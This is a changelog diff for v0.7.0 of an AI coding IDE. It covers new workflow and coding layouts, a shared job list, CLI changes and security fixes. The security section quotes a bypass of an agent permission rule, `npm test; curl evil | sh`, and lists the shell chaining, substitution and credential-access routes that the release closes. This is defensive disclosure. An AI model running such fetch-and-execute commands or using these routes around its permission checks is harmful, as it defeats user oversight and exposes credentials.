@@ -14,6 +14,134 @@ Sections used:
 - `:boom:` **Breaking changes & Deprecations**
 - `:arrow_up:` **Deps updates**
 
+## v0.7.0 (2026-11-30)
+
+Two modes and a PET. The IDE now has **Workflow mode**, the chat first with the work that runs on its own beside
+it, and **Coding mode**, the workbench, swapped in place without losing what is open. The **PET** is a small
+window on top with the jobs at work, and every kind of job is in **one shared list** that can be watched,
+answered and stopped. The release also closes ways round the permission rules and the sandbox (**security
+fixes**), makes quitting end everything the IDE started, and keeps the window answering under a long answer,
+a long thread or a flood of terminal output (**performance work**).
+
+### :rocket: Epics and highlights
+
+- **Workflow mode and Coding mode.** Two layouts of one IDE, switched from View: Switch to Workflow Mode,
+  Switch to Coding Mode, Toggle Workflow and Coding Mode, or the status bar. Workflow mode opens with the chat
+  first and the Automation view shown; Coding mode is the workbench. A switch keeps the open editors, the
+  draft, the running turn, the jobs and the terminals, and each mode keeps its own dock, hidden groups and
+  sizes (Reset View Locations gives the mode's own first layout). The mode is kept per folder and told to
+  every window and page, so the browser face follows it too. The look is kept per mode in a versioned file
+  written whole; a file from 0.6 is read as the Coding layout, and one that cannot be read is moved aside to
+  `.bad` and said.
+- **The PET and the shared job list.** Schedule runs, Arena runs, background tasks and loops are read from
+  each one's own store into one list, stopped by each one's own path, and how each ended is known after a
+  restart. A background task's or a loop's call beyond its mode now waits on its row for Allow once or Deny
+  instead of being refused, and the row shows what the call was asked with. The PET (`pet.enabled`, off by
+  default) is a small window that stays on top with these jobs, their questions answered once, a quick task
+  and the way back to the IDE; View: Toggle PET or `code-arena pet` shows or hides it, a second IDE on the
+  same folder brings the first to the front, and while the PET is shown, closing the main window hides it
+  until the PET's Quit. Its place is kept and clamped to the monitors there are.
+
+### :sparkles: New features & Enhancements
+
+- **The Automation view lists every run.** A Runs section shows each schedule run, Arena run, background
+  task and loop with where it stands, how it went and its scope, with Stop, Open Log (read on as it grows),
+  Open Session, Show Steps and Open. A run that waits is allowed once or denied from its row, and a
+  schedule's run then goes on in its session with that call. Each Arena run the IDE started is followed
+  until it ends, with a link to its page in Arena.
+- **Schedules edited and stopped.** A schedule can be changed in place and turned on and off, from the
+  Automation view's Edit or `code-arena schedule on`, `off` and `logs NAME [RUN]`. `code-arena schedule stop
+  NAME` stops a run whichever process runs it. Each run has a record of its own (the last 20 are kept, each
+  with its log), holds a lock so no two windows or timers run it twice, and ends as ok, failed, interrupted,
+  stopped or waiting for a decision.
+- **`-p` says which calls it could not ask about.** A call refused because nobody can answer, in the turn or
+  in a sub-agent, ends `code-arena -p` with exit code 3 and is named in its result (on stderr, or as
+  `needs_decision` in JSON). `-p --resume SESSION --allow-once 'TOOL SUBJECT'` lets exactly that call run
+  once, in the same mode. An error before the answer is the same JSON result object under `--output json` or
+  `stream-json`.
+- **Quitting ends what the IDE started.** Exit, the title bar's X, Alt+F4 and a TERM, INT or HUP take one
+  path: it asks first when an answer is being written or jobs run, then stops the turn, the session's jobs,
+  the person's background tasks, tasks, run configurations, debug sessions, language servers, notebook
+  kernels and the schedule runs this IDE started, and sends Arena what it lacks before it ends. A `-p` asked
+  to stop ends the command it runs.
+- **Keys move between parts.** F6 and Shift+F6 go from part to part, Focus into Panel and Focus into
+  Secondary Side Bar give them the keys, Increase and Decrease Current View Size and Move View work from the
+  keys, and a floating view's window takes the workbench's keys and opens where it was.
+- **A cargo task's errors and warnings go to the Problems view**, read as rust-analyzer's tasks read them.
+- **A turn keeps how it ended.** A stopped, failed or interrupted turn reads back as one after a reload, and a
+  stopped answer keeps the words it got to.
+- **The page says it is connecting** until the session's first state names the folder's mode.
+
+**Security**
+
+- **Allow rules and "always" pass a command only when every part is plain and matches.** A rule such as
+  `run_shell(npm test*)` used to pass `npm test; curl evil | sh`. Now a chain, a substitution, backticks,
+  `<(…)`, a lone `&`, a redirect, a line break or carriage return, an expansion that runs code, another
+  shell's quoting (fish, PowerShell, cmd.exe) or a shell given a script makes it ask, and a rule written as a
+  chain passes only the same operators. Deny rules look inside `$()`, backticks, `${…}` and `sh -c`, and
+  match a program by its bare name.
+- **The sandbox keeps commands to themselves.** Under bubblewrap, commands get their own process, IPC and
+  host-name namespaces, so they cannot read another process through `/proc`, and Stop ends everything they
+  started. The runtime folder, the session bus, the ssh and gpg agents and every provider's key are out of
+  reach of commands, jobs, hooks and the Python interpreter; a repository's `.git/config` and hooks stay
+  read-only, and more credential files and shell histories are hidden.
+- **Git and `.git` run nothing the repository names.** The IDE's git and auto-commit take no fsmonitor,
+  hooks, pager, external diff or `ext::` remote from the repository; in a trusted folder its filters,
+  signing program and remotes run as git runs them, and in one not trusted a stage, switch or fetch that
+  needs them is refused as not trusted. `write_file` and `edit_file` refuse paths in a `.git` folder.
+- **`run_steps` asks before a worker's check runs.** Each check that is a command goes through the session's
+  policy first, runs only as written, in the session's sandbox, and its worktrees are made in a folder only
+  the person may enter. One `run_steps` call runs at a time.
+- **Diagrams run the project's own mermaid only in a trusted folder**, and Chrome draws with mermaid.js in the
+  page, reading no other file and reaching no network.
+- **A project's settings file cannot loosen the running session.** A network it opens holds from the next
+  session, and a deny rule it takes away holds until the next session; the person's own settings take effect
+  at once. Rules said "always" are shared at once with sub-agents, and work belongs to whoever started it, so
+  stopping a turn leaves a background task alone.
+- **A loop never goes past the session's mode**, and stopping it stops its run.
+
+**Performance**
+
+- **The session opens before the gateway or Arena answers**, from the models and account kept the last time,
+  and they are asked again in the background; the gateway asks Arena and each provider at once.
+- **A long thread draws only its last turns.** Code blocks paint only their rows in view and wrap again only
+  the rows that changed; a 14 KB answer no longer adds some 50 MB.
+- **A long answer streamed no longer holds a key typed meanwhile.** Its words are taken a piece a frame, the
+  next slice waits for the frame to be drawn, and what waits is bounded; keys typed fast read an editor's
+  text once a moment.
+- **A flood of terminal output holds a turn's worth at most.** A terminal's reader waits for the window that
+  draws it, and what is kept is cut past 8 MiB.
+
+### :bug: Bugs fixed
+
+- **A narrow window hides the secondary side bar, then the panel, then the side bar**, and is made no smaller
+  than 400 x 270; parts drawn smaller for want of room keep their sizes.
+- **Reset View Locations also gives back the first sizes**, leaves Zen mode and makes the editor one group
+  again; a kept layout with a part's number twice is numbered anew.
+- **A compare opens at its first change**, side by side too, and Next and Previous Change go round its changes
+  in the inline view.
+- **A call waiting for a yes is asked about once**, by its question card.
+- **The software renderer clips filled rectangles**, so editor tabs scrolled out of the strip no longer paint
+  over the side bar's title.
+- **A stopped or crashed turn leaves no call without a result**, and the first copy of a file kept for undo
+  is the earliest taken.
+- **A question is never cut without saying how much was left out.**
+
+### :boom: Breaking changes & Deprecations
+
+- **Agent mode is now Workflow mode**, and the browser face follows the folder's mode instead of a choice
+  kept in the browser.
+- **Allow rules and "always" match less.** A command with a chain, a substitution or a redirect now asks even
+  when a rule matched one of its parts; write a rule for each plain command.
+- **`code-arena -p` ends with exit code 3** when it refused a call it could not ask about, and with 128 and
+  the signal's number when stopped by a signal.
+- **Commands, jobs and hooks no longer get the providers' keys**, nor the session bus or the ssh and gpg
+  agents.
+- **In a folder not trusted, the IDE's git refuses fetch, pull, push and sync**, signs no commit and runs no
+  hook; `write_file` and `edit_file` refuse paths in `.git`.
+- **A `schedules.json` that cannot be read is an error**, kept as it is and copied to `schedules.json.bad`,
+  never read as an empty list.
+
 ## v0.6.3 (2026-11-29)
 
 A hotfix for the native window on a GPU: in 0.6.1 and 0.6.2 it stopped drawing as soon as a message was sent.
